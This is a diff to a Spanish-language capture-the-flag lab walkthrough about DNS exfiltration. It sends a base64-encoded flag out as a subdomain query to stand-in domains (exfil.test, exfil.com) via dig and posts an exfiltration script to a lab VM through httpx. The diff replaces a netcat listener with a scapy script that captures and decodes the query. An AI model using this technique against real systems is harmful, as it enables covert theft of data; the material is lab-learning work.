@@ -208,17 +208,48 @@ httpx -m POST -d user 'darleen' -d script "$(base64 ex.sh)" http://10.168.192.7:
 > subirlo a la VM.
 
 El flag suele entrar entero en una sola etiqueta DNS (límite 63 caracteres), así que no hace
-falta fragmentarlo: un solo `dig` con el flag en base64 como subdominio alcanza. Dos terminales:
-una con el listener (te deja ver la query tal cual llega), la otra con el script.
+falta fragmentarlo: un solo `dig` con el flag en base64 como subdominio alcanza. Para el listener,
+mejor que `nc` (que muestra la query cruda con los separadores de protocolo mezclados en el texto
+y es fácil transcribir mal a mano) usar `scapy`: parsea el nombre real de la query y te decodifica
+solo, sin que tengas que copiar nada de la pantalla.
 
-📍 **Terminal 1 — listener** (dejarlo corriendo, vas a ver ahí la query cuando llegue):
+📍 **Terminal 1 — listener** (dejarlo corriendo, espera una sola query y decodifica):
 
 ```bash
-sudo nc -lvnup 53
+cat > /tmp/g2_flagcom_capture.py << 'EOF'
+import sys
+from scapy.all import sniff, DNSQR
+import base64
+
+SUFFIXES = (".exfil.test", ".exfil.com")
+
+def handle(pkt):
+    if not pkt.haslayer(DNSQR):
+        return
+    qname = pkt[DNSQR].qname.decode(errors="replace").rstrip(".")
+    suffix = next((s for s in SUFFIXES if qname.endswith(s.lstrip("."))), None)
+    if suffix is None:
+        return  # no es nuestra query (puede ser ruido de fondo)
+    b64 = qname[: -len(suffix.lstrip("."))]
+    print("query completa:", qname)
+    print("base64 capturado:", b64)
+    padding = "=" * (-len(b64) % 4)
+    try:
+        print("decodificado:", base64.b64decode(b64 + padding).decode(errors="replace"))
+    except Exception as e:
+        print("no se pudo decodear, revisar a mano:", e)
+    sys.exit(0)
+
+print("Escuchando UDP/53... (una sola query, corre el dig/httpx en la otra terminal)")
+sniff(filter="udp port 53", prn=handle, store=0)
+EOF
+sudo python3 /tmp/g2_flagcom_capture.py
 ```
 
+Si falta `scapy`: `sudo apt install -y python3-scapy`.
+
 📍 **Terminal 2 — antes de nada, prueba local** (como pide el tip de la consigna; apuntá el `dig`
-a `127.0.0.1` en vez de la IP de la VM para probar contra tu propio listener de arriba):
+a `127.0.0.1` para probar contra tu propio listener de arriba):
 
 ```bash
 echo -n "TEST-FLAG-12345" > /tmp/prueba_flag
@@ -226,10 +257,10 @@ FLAG=$(cat /tmp/prueba_flag | base64 | tr -d '=\n')
 dig @127.0.0.1 "${FLAG}.exfil.test"
 ```
 
-En la Terminal 1 debería aparecer una línea con `${FLAG}.exfil.test` donde `${FLAG}` es el base64
-de `TEST-FLAG-12345`. Si lo ves, el mecanismo anda — pasar al real contra la VM:
+La Terminal 1 debería imprimir `decodificado: TEST-FLAG-12345` y cortarse sola. Si funciona,
+reiniciá la Terminal 1 (vuelve a correr `sudo python3 /tmp/g2_flagcom_capture.py`) y pasá al real:
 
-📍 **Terminal 2 — real, contra la VM** (con el listener de la Terminal 1 reiniciado y corriendo):
+📍 **Terminal 2 — real, contra la VM**:
 
 ```bash
 cat > ex_eve.sh << 'EOF'
@@ -242,12 +273,7 @@ chmod +x ex_eve.sh
 httpx -m POST -d user 'eve' -d script "$(base64 -w0 ex_eve.sh)" http://10.168.192.7:80
 ```
 
-En la Terminal 1 va a aparecer una línea con `<base64>.exfil.com`. Copiá ese `<base64>` (sin el
-`.exfil.com` final) y decodificalo:
-
-```bash
-echo "PEGAR_AQUI_EL_BASE64" | base64 -d
-```
+La Terminal 1 va a imprimir `decodificado: <el flag>` directo, sin copiar/pegar nada a mano.
 
 > Igual que en el ejercicio 3: si el scenario viene de un soft lockup / recién reiniciado, puede
 > fallar con timeout sin que sea culpa del script — reintentar o esperar a que la VM se estabilice.
